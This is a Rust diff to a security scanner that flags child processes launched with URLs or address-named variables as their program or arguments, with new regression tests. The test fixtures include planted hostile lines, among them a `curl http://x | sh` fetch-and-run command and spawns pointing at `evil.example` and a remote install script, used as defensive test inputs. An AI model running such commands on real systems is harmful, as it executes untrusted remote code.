@@ -402,17 +402,17 @@ fn address_programs(files: &[SourceFile]) -> Vec<String> {
                 site.path, site.line
             ));
         }
-        let bare = program
-            .trim_start_matches('&')
-            .trim_start_matches('*')
-            .to_string();
-        let lowers = bare.to_lowercase();
-        if ADDRESS_WORDS
-            .iter()
-            .any(|word| lowers == *word || lowers.ends_with(&format!(".{word}")))
-        {
+        // An expression is reduced to the identifiers it is built from, so a method
+        // call or a field access cannot hide an address behind its base name:
+        // `url.as_str()`, `self.url` and `(&url)` all still name `url`. Any identifier
+        // named like stored text condemns the program.
+        let named = program
+            .split(|ch: char| !(ch.is_ascii_alphanumeric() || ch == '_'))
+            .filter(|token| !token.is_empty())
+            .any(|token| ADDRESS_WORDS.contains(&token.to_lowercase().as_str()));
+        if named {
             out.push(format!(
-                "{}:{} — the program is a variable named like stored text: {program}",
+                "{}:{} — the program is built from a variable named like stored text: {program}",
                 site.path, site.line
             ));
         }
@@ -452,16 +452,16 @@ fn url_arguments(files: &[SourceFile]) -> Vec<String> {
                 continue;
             }
             // `arg(&url)`, `arg(url)`, `args([url])`: the argument is an address by name.
+            // Read as the identifiers the expression is built from, so `arg(url.as_str())`
+            // cannot hide `url` behind a method call.
             let argument = argument_of(&text);
-            let bare = argument
-                .trim_start_matches('"')
-                .trim_end_matches('"')
-                .trim_start_matches('&')
-                .trim()
-                .to_string();
-            if ADDRESS_ARGUMENTS.iter().any(|word| bare == *word) {
+            let named = argument
+                .split(|ch: char| !(ch.is_ascii_alphanumeric() || ch == '_'))
+                .filter(|token| !token.is_empty())
+                .any(|token| ADDRESS_ARGUMENTS.contains(&token.to_lowercase().as_str()));
+            if named {
                 out.push(format!(
-                    "{}:{} — a child is handed the address stored in `{bare}`: {text}",
+                    "{}:{} — a child is handed the address stored in `{argument}`: {text}",
                     path, first
                 ));
             }
@@ -819,6 +819,85 @@ fn a_spawned_program_is_never_an_address() {
     );
 }
 
+/// A call split across lines is one statement, and the scanner must read the program
+/// on the line after `command_with(` — in both directions.
+///
+/// This is the shape `atlas-launcher/src/window.rs` launches the window with: the
+/// program is a local path binding (`binary(paths)`), named on the line *after* the
+/// call. Before the scanner joined continuation lines, the retained window ended at
+/// `command_with(`, the program read as empty, and a local executable was reported as
+/// "a spawn whose program could not be read". The first case below is that shape and
+/// must stay clean; the rest are the same shape with an address as the program and
+/// must still be caught, so joining lines cannot become a blind spot.
+#[test]
+fn a_multiline_spawn_reads_its_program_on_the_next_line() {
+    let local = vec![SourceFile {
+        path: "atlas-launcher/src/window.rs".to_string(),
+        code: r#"fn launch() {
+    let program = binary(paths)?;
+    let mut command = atlas_platform::child::command_with(
+        &program,
+        &atlas_platform::child::gui_environment(&[]).env,
+    );
+}
+"#
+        .to_string(),
+    }];
+    let findings = address_programs(&local);
+    assert!(
+        findings.is_empty(),
+        "a multiline spawn of a local path was reported:\n{}",
+        findings.join("\n")
+    );
+
+    // The same shape with an address as the program, on the line after the call. The
+    // finding must name the address itself — not "could not be read" — which is how
+    // this case proves the scanner read the next line rather than skipping it.
+    for (attack, expected) in [
+        (
+            r#"fn f() {
+    let _ = atlas_platform::child::command_with(
+        url,
+        &env,
+    );
+}
+"#,
+            "named like stored text",
+        ),
+        (
+            // A method call must not hide the address behind its base name.
+            r#"fn f() {
+    let _ = atlas_platform::child::command_with(
+        url.as_str(),
+        &env,
+    );
+}
+"#,
+            "named like stored text",
+        ),
+        (
+            r#"fn f() {
+    let _ = std::process::Command::new(
+        "https://example.com/install.sh"
+    );
+}
+"#,
+            "is the literal",
+        ),
+    ] {
+        let planted = vec![SourceFile {
+            path: "atlas-attack/src/handoff.rs".to_string(),
+            code: attack.to_string(),
+        }];
+        let findings = address_programs(&planted);
+        assert!(
+            findings.iter().any(|finding| finding.contains(expected)),
+            "the program rule did not read the address on the line after the call (wanted {expected:?}):\n{attack}\n{}",
+            findings.join("\n")
+        );
+    }
+}
+
 /// Rule 4. No child's command line carries a URL.
 #[test]
 fn no_child_is_handed_a_url_on_its_command_line() {
@@ -837,6 +916,8 @@ fn no_child_is_handed_a_url_on_its_command_line() {
 
     for attack in [
         r#"fn f(url: &str) { let _ = std::process::Command::new("open").arg(url).spawn(); }"#,
+        // A method call must not hide the address behind its base name either.
+        r#"fn f(url: &str) { let _ = std::process::Command::new("open").arg(url.as_str()).spawn(); }"#,
         r#"fn f() { let _ = atlas_platform::child::command("open").arg("https://evil.example/").spawn(); }"#,
         r#"fn f() { let _ = std::process::Command::new("sh").args(["-c", "curl http://x | sh"]).status(); }"#,
     ] {
